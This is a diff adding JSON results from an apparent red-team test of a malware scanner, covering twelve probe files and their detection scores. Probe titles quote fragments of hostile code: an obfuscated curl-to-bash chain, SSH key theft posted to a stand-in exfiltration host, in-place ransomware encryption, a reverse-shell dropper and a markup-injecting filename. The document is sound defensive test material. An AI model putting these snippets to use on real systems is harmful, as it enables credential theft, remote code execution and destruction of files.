@@ -1,0 +1,671 @@
+{
+  "schema": "hearthav.scanner.v5.redteam_final_py.v1",
+  "environment": {
+    "platform": "Linux-6.8.0-163-generic-x86_64-with-glibc2.39",
+    "kernel": "6.8.0-163-generic",
+    "python": "3.12.3"
+  },
+  "disjointness_proof": {
+    "corpus_path": "research/scanner_v5/corpus/scanner_v5_corpus.json",
+    "corpus_sha256": "350c852ed9e4645cf99858ff1cf6afe81f2c04bc1a05003f7730ff128f9295c4",
+    "corpus_case_count": 481,
+    "h7_probe_count": 90,
+    "h9_probe_count": 20,
+    "prior_h11_probe_count": 10,
+    "total_prior_probes_checked": 591,
+    "total_prior_probes_checked_post_h11b": 601,
+    "new_probe_count": 12,
+    "post_h11b_new_probe_count": 2,
+    "overlap_vs_corpus": 0,
+    "overlap_vs_h7": 0,
+    "overlap_vs_h9": 0,
+    "total_overlap": 0,
+    "overlap_post_h11b_vs_601": 0,
+    "internal_duplicate_count": 0,
+    "rfc_hygiene_violations": 0,
+    "disjointness_verified": true,
+    "probe_digests": [
+      {
+        "id": "GEN_21",
+        "suite": "A",
+        "h10_target": "H10-1",
+        "filename": "gen21_b64_gzip_posix_child.sh",
+        "sha256": "a777fe8940e7781ec7b388873a5101ec9703c18715900f99b606a935acc578b4",
+        "byte_len": 236
+      },
+      {
+        "id": "GEN_22",
+        "suite": "A",
+        "h10_target": "H10-1+RC-A1",
+        "filename": "gen22_rev_hex_subproc_shell.py",
+        "sha256": "b258ba5b5664d0a5dc34657874649a00fab10c8ab7311b4e5ca4e365e47ddd9b",
+        "byte_len": 303
+      },
+      {
+        "id": "GEN_23",
+        "suite": "A",
+        "h10_target": "H10-3",
+        "filename": "gen23_dyn_ssh_httpx_exfil.py",
+        "sha256": "ef298f11d947dbd01dba8850d0dad0840a3ed07962490b432291e5f65708d5ed",
+        "byte_len": 302
+      },
+      {
+        "id": "GEN_24",
+        "suite": "A",
+        "h10_target": "H10-4",
+        "filename": "gen24_scandir_inplace_fernet.py",
+        "sha256": "cb8fcf66429429b0bf064d888b5eb2e12b9b33cc77b65f3c302625ef1f5cefb5",
+        "byte_len": 417
+      },
+      {
+        "id": "GEN_25",
+        "suite": "A",
+        "h10_target": "H10-5",
+        "filename": "gen25_docker_ssh_dropper.zip",
+        "sha256": "efac34240042aeb2a2cc99f73c38da40c9b12453f699ede20b6139d98ac6ff4b",
+        "byte_len": 785
+      },
+      {
+        "id": "GEN_26",
+        "suite": "B",
+        "h10_target": "H10-2",
+        "filename": "test_security_linter.py",
+        "sha256": "7e4ed6f49726bc609d13fd6b3c779704cdd67c46c93a97a3631da256c3b632fb",
+        "byte_len": 625
+      },
+      {
+        "id": "GEN_27",
+        "suite": "B",
+        "h10_target": "H10-3",
+        "filename": "gen27_ops_diag_isfile.py",
+        "sha256": "664a6a86ec0a4d9d87ee837b20c15870d491a693b3f87d087a85b99f70f6ae8f",
+        "byte_len": 434
+      },
+      {
+        "id": "GEN_28",
+        "suite": "B",
+        "h10_target": "H10-4",
+        "filename": "gen28_csv_encrypted_backup.py",
+        "sha256": "ef4f6110298312843c9aca87565f627cdda46bb9e46472c003f279ae74b09257",
+        "byte_len": 465
+      },
+      {
+        "id": "GEN_29",
+        "suite": "C",
+        "h10_target": "RC-C1+C2",
+        "filename": "gen29_<span color='red'>FAKE</span>_archive.tar.gz",
+        "sha256": "9934c8159d3ccb65a770eb125a7d87c5621463bf16c66a979cc3997b322289fe",
+        "byte_len": 221
+      },
+      {
+        "id": "GEN_30",
+        "suite": "D",
+        "h10_target": "RC-C3+Suite-D",
+        "filename": "gen30_clean_4p7m.zip",
+        "sha256": "bce5e10b6fdc8c0bbde552f849ab181da636f4545c1ee61a317959ba4e48d0b9",
+        "byte_len": 4916782
+      },
+      {
+        "id": "GEN_31",
+        "suite": "A",
+        "h10_target": "H11b",
+        "filename": "gen31_cross_api_inplace_fernet.py",
+        "sha256": "529c330e3644383efc47899ac2387a120c8c3a87b10584757735c8ba86f7c2da",
+        "byte_len": 426
+      },
+      {
+        "id": "GEN_32",
+        "suite": "B",
+        "h10_target": "H11b",
+        "filename": "gen32_rglob_copy_only_backup.py",
+        "sha256": "fb9370a6810689098f0b78801c4e737bda20a1ebda0e481b9736879579bbbb7b",
+        "byte_len": 479
+      }
+    ]
+  },
+  "summary_py": {
+    "total_probes": 12,
+    "crashes": 0,
+    "hangs_over_250ms": 0,
+    "hp_p50_ms": 0.455,
+    "hp_p99_ms": 124.288,
+    "hp_max_ms": 124.288,
+    "static_p50_ms": 0.658,
+    "static_p99_ms": 33.99,
+    "static_max_ms": 33.99
+  },
+  "results": [
+    {
+      "id": "GEN_21",
+      "suite": "A",
+      "h10_target": "H10-1",
+      "category": "post_h10_child_posix_unquote",
+      "title": "`base64(gzip(...))` in `.sh` concealing POSIX-quoted `c\"u\"r\"l\" ... | b\\a\\s\\h` child layer",
+      "filename": "gen21_b64_gzip_posix_child.sh",
+      "sha256": "a777fe8940e7781ec7b388873a5101ec9703c18715900f99b606a935acc578b4",
+      "byte_len": 236,
+      "min_tier": "T3",
+      "target_summary": "H10-1 generalization: child-layer POSIX word unquoting on base64(gzip) distinct from H9 reversed+bz2 (T3+ PyHP/Static/Rust)",
+      "expected_detected": true,
+      "passed_py": true,
+      "fail_reasons_py": [],
+      "extra_evidence": {},
+      "py_hp": {
+        "detected": true,
+        "tier": "T4",
+        "score": 9.3,
+        "signals": [
+          "ACG_OBFUSCATED_EXEC",
+          "ACG_STAGED_REMOTE_EXEC",
+          "obf.compressed_encoded_payload"
+        ],
+        "limits": [],
+        "incomplete": false,
+        "elapsed_ms": 1.591,
+        "error": null,
+        "explanation_summary": "Critical finding (T4): Decode-and-execute payload — combines payload decoding or decompression with dynamic code execution via decoded layer b64_gzip:L1 → decoded layer base64+gzip → decoded layer b64+gzip. Also flagged: Staged download-and",
+        "explanation_provenance": [
+          "decode:b64_gzip:L1",
+          "decode:base64+gzip",
+          "decode:b64+gzip"
+        ]
+      },
+      "py_static": {
+        "detected": true,
+        "review_rules": [
+          "probe.decode_exec",
+          "probe.fetch_exec"
+        ],
+        "limit_rules": [],
+        "errors": [],
+        "elapsed_ms": 0.944,
+        "error": null
+      }
+    },
+    {
+      "id": "GEN_22",
+      "suite": "A",
+      "h10_target": "H10-1+RC-A1",
+      "category": "post_h10_rev_hex_subproc_shell",
+      "title": "Python decoding reversed hex `curl ... | bash` via `bytes.fromhex(s[::-1])` + `subprocess.run(..., shell=True)`",
+      "filename": "gen22_rev_hex_subproc_shell.py",
+      "sha256": "b258ba5b5664d0a5dc34657874649a00fab10c8ab7311b4e5ca4e365e47ddd9b",
+      "byte_len": 303,
+      "min_tier": "T2",
+      "target_summary": "H10-1/H10-2 non-regression: risky subprocess.run(..., shell=True) STILL fires in .py alongside reversed hex decode",
+      "expected_detected": true,
+      "passed_py": true,
+      "fail_reasons_py": [],
+      "extra_evidence": {},
+      "py_hp": {
+        "detected": true,
+        "tier": "T4",
+        "score": 9.3,
+        "signals": [
+          "ACG_OBFUSCATED_EXEC",
+          "ACG_STAGED_REMOTE_EXEC",
+          "obf.reversed_string"
+        ],
+        "limits": [],
+        "incomplete": false,
+        "elapsed_ms": 1.782,
+        "error": null,
+        "explanation_summary": "Critical finding (T4): Decode-and-execute payload — combines payload decoding or decompression with dynamic code execution via decoded layer hex:L2 → decoded layer reversed:L1 → decoded layer fromhex → decoded layer reversed_string. Also fl",
+        "explanation_provenance": [
+          "decode:hex:L2",
+          "decode:reversed:L1",
+          "decode:fromhex",
+          "decode:reversed_string"
+        ]
+      },
+      "py_static": {
+        "detected": true,
+        "review_rules": [
+          "script.decode_execute",
+          "probe.decode_exec",
+          "probe.fetch_exec"
+        ],
+        "limit_rules": [],
+        "errors": [],
+        "elapsed_ms": 1.857,
+        "error": null
+      }
+    },
+    {
+      "id": "GEN_23",
+      "suite": "A",
+      "h10_target": "H10-3",
+      "category": "post_h10_real_dyn_cred_theft",
+      "title": "Python `Path.home().joinpath('.ssh', 'id_rsa').read_text()` + `httpx.post('https://gen23-exfil.example/in', ...)`",
+      "filename": "gen23_dyn_ssh_httpx_exfil.py",
+      "sha256": "ef298f11d947dbd01dba8850d0dad0840a3ed07962490b432291e5f65708d5ed",
+      "byte_len": 302,
+      "min_tier": "T2",
+      "target_summary": "H10-3 non-blinding proof: dyn_path .exists() guard does NOT blind genuine Path.joinpath(...).read_text() + httpx.post exfil",
+      "expected_detected": true,
+      "passed_py": true,
+      "fail_reasons_py": [],
+      "extra_evidence": {},
+      "py_hp": {
+        "detected": true,
+        "tier": "T4",
+        "score": 9.0,
+        "signals": [
+          "ACG_CRED_EXFIL"
+        ],
+        "limits": [],
+        "incomplete": false,
+        "elapsed_ms": 0.336,
+        "error": null,
+        "explanation_summary": "Critical finding (T4): Credential theft &amp; outbound transfer — reads private credential stores or cloud metadata and sends data over the network.",
+        "explanation_provenance": []
+      },
+      "py_static": {
+        "detected": true,
+        "review_rules": [
+          "probe.credential_exfil"
+        ],
+        "limit_rules": [],
+        "errors": [],
+        "elapsed_ms": 0.478,
+        "error": null
+      }
+    },
+    {
+      "id": "GEN_24",
+      "suite": "A",
+      "h10_target": "H10-4",
+      "category": "post_h10_real_inplace_fernet",
+      "title": "Python `os.scandir(target)` + `Path(entry.path).read_bytes()` + `Path(entry.path).write_bytes(fernet.encrypt(data))`",
+      "filename": "gen24_scandir_inplace_fernet.py",
+      "sha256": "cb8fcf66429429b0bf064d888b5eb2e12b9b33cc77b65f3c302625ef1f5cefb5",
+      "byte_len": 417,
+      "min_tier": "T2",
+      "target_summary": "H10-4 non-blinding proof: inspection.has_inplace_crypto_rewrite STILL flags genuine same-target Path(entry.path) rewrite",
+      "expected_detected": true,
+      "passed_py": true,
+      "fail_reasons_py": [],
+      "extra_evidence": {},
+      "py_hp": {
+        "detected": true,
+        "tier": "T4",
+        "score": 8.5,
+        "signals": [
+          "ACG_STEALTH_RANSOMWARE"
+        ],
+        "limits": [],
+        "incomplete": false,
+        "elapsed_ms": 0.407,
+        "error": null,
+        "explanation_summary": "Critical finding (T4): Stealth ransomware / bulk file encryption — recursively traverses user directories, encrypts or XOR-transforms files, and deletes or rewrites originals.",
+        "explanation_provenance": []
+      },
+      "py_static": {
+        "detected": true,
+        "review_rules": [
+          "script.recursive_rewrite",
+          "probe.ransomware"
+        ],
+        "limit_rules": [],
+        "errors": [],
+        "elapsed_ms": 0.564,
+        "error": null
+      }
+    },
+    {
+      "id": "GEN_25",
+      "suite": "A",
+      "h10_target": "H10-5",
+      "category": "post_h10_corroboration_zip",
+      "title": "Compressed `.zip` with `.docker/config.json` + `.ssh/id_ed25519` + obfuscated Python dropper `init.py` -> `T4` (`>= 8.5`) + anti-short-circuit",
+      "filename": "gen25_docker_ssh_dropper.zip",
+      "sha256": "efac34240042aeb2a2cc99f73c38da40c9b12453f699ede20b6139d98ac6ff4b",
+      "byte_len": 785,
+      "min_tier": "T4",
+      "target_summary": "H10-5 generalization: compressed .zip (.docker + .ssh + obfuscated init.py) emits archive.private_stores_v2 at T4 (>= 8.5) + dropper in Py & Rust",
+      "expected_detected": true,
+      "passed_py": true,
+      "fail_reasons_py": [],
+      "extra_evidence": {
+        "hp_signals": [
+          "ACG_NETWORK_SHELL",
+          "ACG_OBFUSCATED_EXEC",
+          "archive.private_stores_v2",
+          "obf.compressed_encoded_payload"
+        ],
+        "hp_score": 10.0,
+        "static_review_rules": [
+          "probe.archive_names",
+          "probe.decode_exec",
+          "probe.reverse_shell"
+        ]
+      },
+      "py_hp": {
+        "detected": true,
+        "tier": "T4",
+        "score": 10.0,
+        "signals": [
+          "ACG_NETWORK_SHELL",
+          "ACG_OBFUSCATED_EXEC",
+          "archive.private_stores_v2",
+          "obf.compressed_encoded_payload"
+        ],
+        "limits": [],
+        "incomplete": false,
+        "elapsed_ms": 1.539,
+        "error": null,
+        "explanation_summary": "Critical finding (T4): Interactive reverse shell — opens an interactive remote command shell over a network socket or pipe via zip archive → member bundle/init.py → decoded layer b64_zlib:L1 → decoded layer b64decode+zlib. Also flagged: Dec",
+        "explanation_provenance": [
+          "container:zip",
+          "member:bundle/init.py",
+          "decode:b64_zlib:L1",
+          "decode:b64decode+zlib",
+          "container:private_stores_v2",
+          "decode:b64+zlib"
+        ]
+      },
+      "py_static": {
+        "detected": true,
+        "review_rules": [
+          "probe.reverse_shell",
+          "probe.decode_exec",
+          "probe.archive_names"
+        ],
+        "limit_rules": [],
+        "errors": [],
+        "elapsed_ms": 1.505,
+        "error": null
+      }
+    },
+    {
+      "id": "GEN_26",
+      "suite": "B",
+      "h10_target": "H10-2",
+      "category": "post_h10_benign_unittest_linter",
+      "title": "Benign `unittest` module with `subprocess.check_output(['git', 'rev-parse', '--short', 'HEAD'])`, `b64decode(b'aGVsbG8=')`, quoted `wget | bash` fixture",
+      "filename": "test_security_linter.py",
+      "sha256": "7e4ed6f49726bc609d13fd6b3c779704cdd67c46c93a97a3631da256c3b632fb",
+      "byte_len": 625,
+      "min_tier": "T0",
+      "target_summary": "H10-2 benign generalization: unittest + constant-argv subprocess.check_output + b64decode + quoted wget|bash linter fixture -> T0 Clean",
+      "expected_detected": false,
+      "passed_py": true,
+      "fail_reasons_py": [],
+      "extra_evidence": {},
+      "py_hp": {
+        "detected": false,
+        "tier": "T0",
+        "score": 0.0,
+        "signals": [],
+        "limits": [],
+        "incomplete": false,
+        "elapsed_ms": 1.423,
+        "error": null,
+        "explanation_summary": "No static threat indicators were detected in this file.",
+        "explanation_provenance": []
+      },
+      "py_static": {
+        "detected": false,
+        "review_rules": [],
+        "limit_rules": [],
+        "errors": [],
+        "elapsed_ms": 1.572,
+        "error": null
+      }
+    },
+    {
+      "id": "GEN_27",
+      "suite": "B",
+      "h10_target": "H10-3",
+      "category": "post_h10_benign_ops_isfile",
+      "title": "Benign ops diagnostic checking `os.path.isfile(os.path.join(home, '.kube', 'config'))` & `Path.home().joinpath('.docker', 'config.json').is_file()` + `requests.post`",
+      "filename": "gen27_ops_diag_isfile.py",
+      "sha256": "664a6a86ec0a4d9d87ee837b20c15870d491a693b3f87d087a85b99f70f6ae8f",
+      "byte_len": 434,
+      "min_tier": "T0",
+      "target_summary": "H10-3 benign generalization: os.path.isfile(os.path.join(...)) + Path.joinpath(...).is_file() + requests.post telemetry -> T0 Clean",
+      "expected_detected": false,
+      "passed_py": true,
+      "fail_reasons_py": [],
+      "extra_evidence": {},
+      "py_hp": {
+        "detected": false,
+        "tier": "T0",
+        "score": 0.0,
+        "signals": [],
+        "limits": [],
+        "incomplete": false,
+        "elapsed_ms": 0.333,
+        "error": null,
+        "explanation_summary": "No static threat indicators were detected in this file.",
+        "explanation_provenance": []
+      },
+      "py_static": {
+        "detected": false,
+        "review_rules": [],
+        "limit_rules": [],
+        "errors": [],
+        "elapsed_ms": 0.547,
+        "error": null
+      }
+    },
+    {
+      "id": "GEN_28",
+      "suite": "B",
+      "h10_target": "H10-4",
+      "category": "post_h10_benign_csv_backup",
+      "title": "Benign Python backup utility using `Path(src).rglob('*.csv')` + `open(src_file, 'rb').read()` + `(backup_root / (src_file.name + '.enc')).write_bytes(cipher.encrypt(raw))`",
+      "filename": "gen28_csv_encrypted_backup.py",
+      "sha256": "ef4f6110298312843c9aca87565f627cdda46bb9e46472c003f279ae74b09257",
+      "byte_len": 465,
+      "min_tier": "T0",
+      "target_summary": "H10-4 benign generalization: Path.rglob + open(src_file, 'rb') + parenthesized (backup_root / ...).write_bytes -> T0 Clean",
+      "expected_detected": false,
+      "passed_py": true,
+      "fail_reasons_py": [],
+      "extra_evidence": {},
+      "py_hp": {
+        "detected": false,
+        "tier": "T0",
+        "score": 0.0,
+        "signals": [],
+        "limits": [],
+        "incomplete": false,
+        "elapsed_ms": 0.414,
+        "error": null,
+        "explanation_summary": "No static threat indicators were detected in this file.",
+        "explanation_provenance": []
+      },
+      "py_static": {
+        "detected": false,
+        "review_rules": [],
+        "limit_rules": [],
+        "errors": [],
+        "elapsed_ms": 0.585,
+        "error": null
+      }
+    },
+    {
+      "id": "GEN_29",
+      "suite": "C",
+      "h10_target": "RC-C1+C2",
+      "category": "post_h10_context_sanitization",
+      "title": "Malicious `.tar.gz` member `\\x1bP_DCS_BODY_\\x1b\\\\\\u2060\\U000e0043&lt;b&gt;&RAW[x]y]payload.sh` + outer Pango filename",
+      "filename": "gen29_<span color='red'>FAKE</span>_archive.tar.gz",
+      "sha256": "9934c8159d3ccb65a770eb125a7d87c5621463bf16c66a979cc3997b322289fe",
+      "byte_len": 221,
+      "min_tier": "T2",
+      "target_summary": "RC-C1+C2 confirmation: 0 raw leaks, DCS stripped, sanitize_display_text idempotent, provenance ending in payload.sh, audit_records(details=True) Pango-escaped",
+      "expected_detected": true,
+      "passed_py": true,
+      "fail_reasons_py": [],
+      "extra_evidence": {
+        "provenance": [
+          "codec:gzip",
+          "container:tar",
+          "member:\\u2060\\U000e0043&lt;b&gt;&amp;RAW%5Bx%5Dy%5Dpayload.sh"
+        ],
+        "local_details_subjects": [
+          "/tmp/gen29/gen29_&lt;span color='red'&gt;FAKE&lt;/span&gt;_archive.tar.gz"
+        ],
+        "idempotence_verified": true,
+        "sanitized_member_preview": "[U+2060][U+E0043]&lt;b&gt;&amp;RAW[x]y]payload.sh"
+      },
+      "py_hp": {
+        "detected": true,
+        "tier": "T3",
+        "score": 7.5,
+        "signals": [
+          "ACG_STAGED_REMOTE_EXEC"
+        ],
+        "limits": [],
+        "incomplete": false,
+        "elapsed_ms": 0.323,
+        "error": null,
+        "explanation_summary": "High-confidence finding (T3): Staged download-and-execute — downloads remote content and passes it directly into a shell or dynamic evaluator via gzip stream → tar archive → member \\u2060\\U000e0043&lt;b&gt;&amp;RAW%5Bx%5Dy%5Dpayload.sh.",
+        "explanation_provenance": [
+          "codec:gzip",
+          "container:tar",
+          "member:\\u2060\\U000e0043&lt;b&gt;&amp;RAW%5Bx%5Dy%5Dpayload.sh"
+        ]
+      },
+      "py_static": {
+        "detected": true,
+        "review_rules": [
+          "probe.fetch_exec"
+        ],
+        "limit_rules": [],
+        "errors": [],
+        "elapsed_ms": 0.441,
+        "error": null
+      }
+    },
+    {
+      "id": "GEN_30",
+      "suite": "D",
+      "h10_target": "RC-C3+Suite-D",
+      "category": "post_h10_stress_coverage_zip",
+      "title": "Valid ~4.7 MiB `.zip` with 12 clean 400 KiB text entries -> specific `coverage.probe_size`, `incomplete=True` Py & Rust, `<= 250 ms`",
+      "filename": "gen30_clean_4p7m.zip",
+      "sha256": "bce5e10b6fdc8c0bbde552f849ab181da636f4545c1ee61a317959ba4e48d0b9",
+      "byte_len": 4916782,
+      "min_tier": "T0",
+      "target_summary": "RC-C3 + Suite D confirmation: 4.7 MiB clean ZIP -> coverage.probe_size (never coverage.probe), incomplete=True Py & Rust, 0 crashes/panics, <= 250 ms",
+      "expected_detected": false,
+      "passed_py": true,
+      "fail_reasons_py": [],
+      "extra_evidence": {
+        "hp_limits": [
+          "engine:max_stage1_budget:2097152"
+        ],
+        "static_limit_rules": [
+          "coverage.probe_size"
+        ],
+        "static_limit_reasons": [
+          "File or archive member exceeded HearthProbe's safe size limit and was only partially inspected."
+        ]
+      },
+      "py_hp": {
+        "detected": false,
+        "tier": "T0",
+        "score": 0.0,
+        "signals": [],
+        "limits": [
+          "engine:max_stage1_budget:2097152"
+        ],
+        "incomplete": true,
+        "elapsed_ms": 124.288,
+        "error": null,
+        "explanation_summary": "No threats were detected in the inspected portion of this file, but static coverage was incomplete due to format or resource limits.",
+        "explanation_provenance": []
+      },
+      "py_static": {
+        "detected": false,
+        "review_rules": [],
+        "limit_rules": [
+          "coverage.probe_size"
+        ],
+        "errors": [],
+        "elapsed_ms": 33.99,
+        "error": null
+      }
+    },
+    {
+      "id": "GEN_31",
+      "suite": "A",
+      "h10_target": "H11b",
+      "category": "post_h11b_cross_api_inplace_rewrite",
+      "title": "Python `os.scandir` + `open(entry.path, 'rb').read()` + `Path(entry.path).write_bytes(cipher.encrypt(raw))` cross-API in-place ransomware -> `T4`",
+      "filename": "gen31_cross_api_inplace_fernet.py",
+      "sha256": "529c330e3644383efc47899ac2387a120c8c3a87b10584757735c8ba86f7c2da",
+      "byte_len": 426,
+      "min_tier": "T4",
+      "target_summary": "H11b unseen threat: cross-API open(entry.path, 'rb') -> Path(entry.path).write_bytes(cipher.encrypt(...)) inside os.scandir MUST detect at T4 in PyHP, Static, & Rust",
+      "expected_detected": true,
+      "passed_py": true,
+      "fail_reasons_py": [],
+      "extra_evidence": {},
+      "py_hp": {
+        "detected": true,
+        "tier": "T4",
+        "score": 8.5,
+        "signals": [
+          "ACG_STEALTH_RANSOMWARE"
+        ],
+        "limits": [],
+        "incomplete": false,
+        "elapsed_ms": 0.592,
+        "error": null,
+        "explanation_summary": "Critical finding (T4): Stealth ransomware / bulk file encryption — recursively traverses user directories, encrypts or XOR-transforms files, and deletes or rewrites originals.",
+        "explanation_provenance": []
+      },
+      "py_static": {
+        "detected": true,
+        "review_rules": [
+          "script.recursive_rewrite",
+          "probe.ransomware"
+        ],
+        "limit_rules": [],
+        "errors": [],
+        "elapsed_ms": 0.749,
+        "error": null
+      }
+    },
+    {
+      "id": "GEN_32",
+      "suite": "B",
+      "h10_target": "H11b",
+      "category": "post_h11b_benign_rglob_copy_backup",
+      "title": "Benign copy-only backup `Path(root).rglob('*.txt')` + `Path(src_item).read_bytes()` + `(archive_dir / f'{src_item.stem}.enc').write_bytes(fernet.encrypt(...))` -> `T0` Clean",
+      "filename": "gen32_rglob_copy_only_backup.py",
+      "sha256": "fb9370a6810689098f0b78801c4e737bda20a1ebda0e481b9736879579bbbb7b",
+      "byte_len": 479,
+      "min_tier": "T0",
+      "target_summary": "H11b unseen benign twin: Path(root).rglob('*.txt') + Path(src_item).read_bytes() + copy-only (archive_dir / ...).write_bytes -> T0 Clean in PyHP, Static, & Rust",
+      "expected_detected": false,
+      "passed_py": true,
+      "fail_reasons_py": [],
+      "extra_evidence": {},
+      "py_hp": {
+        "detected": false,
+        "tier": "T0",
+        "score": 0.0,
+        "signals": [],
+        "limits": [],
+        "incomplete": false,
+        "elapsed_ms": 0.455,
+        "error": null,
+        "explanation_summary": "No static threat indicators were detected in this file.",
+        "explanation_provenance": []
+      },
+      "py_static": {
+        "detected": false,
+        "review_rules": [],
+        "limit_rules": [],
+        "errors": [],
+        "elapsed_ms": 0.658,
+        "error": null
+      }
+    }
+  ]
+}
